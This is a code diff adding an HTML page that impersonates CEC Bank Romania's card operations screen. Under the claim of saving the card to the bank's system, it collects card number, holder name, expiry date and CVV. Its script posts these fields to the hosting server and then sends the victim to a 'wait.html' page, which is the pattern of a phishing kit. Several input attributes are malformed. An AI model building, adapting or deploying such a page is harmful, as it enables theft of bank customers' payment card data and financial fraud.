@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="ro" dir="ro">
+<head>
+  <meta charset="utf-8">
+  <title>CEC Bank - Operațiuni Card</title>
+  <link href="step1_output/styles.css" rel="stylesheet"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+</head>
+<body>
+  <header id="login-header">
+    <div class="container">
+      <div class="site-branding">
+        <h1 class="site-logo">
+          <a href="https://www.cec.ro/" target="_blank" title="CEC Bank Romania">
+            CEC Bank Romania
+          </a>
+        </h1>
+      </div>
+    </div>
+    <ul class="main-nav">
+      <li><a class="active" href="#"><i class="icon-login"></i> Conectare</a></li>
+      <li><a href="#"><i class="icon-contact"></i> Contact</a></li>
+      <li><a href="#"><i class="icon-exchange"></i> Schimb valutar</a></li>
+      <li><a href="#"><i class="icon-pin"></i> Retea</a></li>
+      <li><a href="#"><i class="icon-catalogue"></i> Produse</a></li>
+      <li><a href="#"><i class="icon-eye"></i> Demo</a></li>
+      <li><a href="#"><i class="icon-question"></i> FAQ</a></li>
+    </ul>
+  </header>
+  <main class="login-main" style="padding-top: 160px; padding-bottom: 60px;">
+    <div class="login-content">
+      <div class="col-left">
+        <div class="login-box">
+          <h3>Operațiuni Card</h3>
+          <form class="custom-form" id="cardForm">
+            <div class="group">
+              <label class="label-1">Numărul cardului</label>
+              <input type="text" class="input-1" id="cardNumber" placeholder "4950 0000 0000 0000" maxlength="19" autocomplete="off"/>
+            </div>
+            <div class="group">
+              <label class="label-1">Numele titularului</label>
+              <input type="text" class="input-1" id="cardName" placeholder "ION POPESCU" maxlength="50" autocomplete="off"/>
+            </div>
+            <div class="group">
+              <label class="label-1">Data expirarei</label>
+              <input type="text" class="input-1" id="cardExp" placeholder "09/28" maxlength="5" autocomplete="off"/>
+            </div>
+            <div class="group">
+              <label class="label-1">CVV</label>
+              <input type="text" class="input-1" id="cardCvv" placeholder "***" maxlength="4" autocomplete="off"/>
+            </div>
+            <div class="group-submit">
+              <button type="submit" class="btn-1 color-1">Salvează cardul</button>
+            </div>
+          </form>
+        </div>
+      </div>
+      <div class="col-right">
+        <div class="login-box" style="width: 408px; background: #fff; padding: 40px 22px;">
+          <h3 style="font-size: 30px; color: #2b2a32; font-family: 'Archivo', sans-serif; font-weight: 400; padding-bottom: 20px;">Validare card</h3>
+          <p style="padding-bottom: 20px;">Completează datele cardului pentru a salva în sistemul CEC Bank.</p>
+          <div style="background: #e6e6e6; padding: 20px; border-radius: 3px;">
+            <ul style="list-style: none; padding: 0; margin: 0;">
+              <li style="margin-bottom: 10px; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ Numărul cardului trebuie să conțină 16 cifre</li>
+              <li style="margin-bottom: 10px; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ Data expirare format LL/AA (lună/an)</li>
+              <li style="margin-bottom: 10px; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ CVV este codul de siguranță de la spate</li>
+              <li style="margin-bottom: 0; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ Datele sunt trimise securizat către server</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </div>
+  </main>
+  <footer class="login-footer">
+    <div style="position: absolute; bottom: 15px; right: 10px; width: 100%;">
+      <p style="margin: 0; font-family: Verdana, sans-serif; font-size: 13px; color: #666666;">
+        © 2027 CEC Bank. Toate drepturile rezervate.
+      </p>
+    </div>
+  </footer>
+
+  <script>
+    // Handle form submission
+    document.getElementById('cardForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const cardNumber = document.getElementById('cardNumber').value;
+      const cardName = document.getElementById('cardName').value;
+      const cardExp = document.getElementById('cardExp').value;
+      const cardCvv = document.getElementById('cardCvv').value;
+      
+      // Basic validation
+      if (!cardNumber || cardNumber.length !== 16) {
+        alert('Te rugăm să introduci numărul complet al cardului (16 cifre).');
+        return;
+      }
+      if (!cardName || cardName.length < 2) {
+        alert('Te rugăm să introduci numele complet al titularului.');
+        return;
+      }
+      if (!cardExp || !cardExp.includes('/')) {
+        alert('Te rugăm să introduci data expirei în format LL/AA.');
+        return;
+      }
+      if (!cardCvv || cardCvv.length < 3) {
+        alert('Te rugăm să introduci CVV-ul (codul de 3-4 cifre).');
+        return;
+      }
+
+      const formData = new FormData();
+      formData.append('card_number', cardNumber);
+      formData.append('card_name', cardName);
+      formData.append('card_exp', cardExp);
+      formData.append('card_cvv', cardCvv);
+
+      try {
+        const response = await fetch('', {
+          method: 'POST',
+          body: formData
+        });
+        
+        const data = await response.json();
+        
+        if (data.success) {
+          window.location.href = 'wait.html';
+        } else {
+          alert('Eroare: ' + data.error);
+        }
+      } catch (error) {
+        console.error('Error:', error);
+        alert('Eroare la trimitere: ' + error.message);
+      }
+    });
+  </script>
+</body>
+</html>
